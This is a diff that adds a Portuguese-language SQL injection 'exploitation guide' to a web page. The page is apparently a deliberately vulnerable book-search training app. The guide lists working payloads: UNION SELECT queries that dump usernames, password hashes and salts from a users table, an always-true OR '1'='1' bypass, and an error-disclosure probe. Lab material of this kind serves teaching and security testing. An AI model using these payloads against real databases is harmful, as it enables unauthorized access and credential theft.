@@ -578,6 +578,25 @@
                         </form> 
                     </td>
                 </tr>
+                <tr>
+                    <td valign="top">
+                        <div style="max-width:400px; background:#fff8dc; border:1px solid #d4b106; padding:10px; font-size:9pt; text-align:left">
+                            <b>Guia de exploração &mdash; SQL Injection (formulário vulnerável)</b>
+                            <p style="margin:6px 0">Vários campos são concatenados sem validação. Formas:</p>
+                            <ol style="margin:0; padding-left:18px">
+                                <li><b>UNION numérica</b> &mdash; campo <i>Price more then</i> (o SELECT tem 6 colunas):<br>
+                                    <code style="word-break:break-all">0 UNION SELECT username, password, salt, NULL, NULL, NULL FROM users -- </code><br>
+                                    dumpa as credenciais na Output Box.</li>
+                                <li style="margin-top:6px"><b>UNION em texto</b> &mdash; campo <i>Title</i>:<br>
+                                    <code style="word-break:break-all">%' UNION SELECT username, password, salt, NULL, NULL, NULL FROM users -- </code></li>
+                                <li style="margin-top:6px"><b>Sempre verdadeiro</b> &mdash; campo <i>Title</i>: <code>%' OR '1'='1' -- </code> (devolve todos os livros).</li>
+                                <li style="margin-top:6px"><b>Divulgação de erro</b> &mdash; pôr <code>1'</code> em <i>Price more then</i> revela o erro da BD.</li>
+                            </ol>
+                        </div>
+                    </td>
+                    <td></td>
+                    <td></td>
+                </tr>
             </table>
             <br>
             <table style="width: 820px" border="1" cellpadding="1">
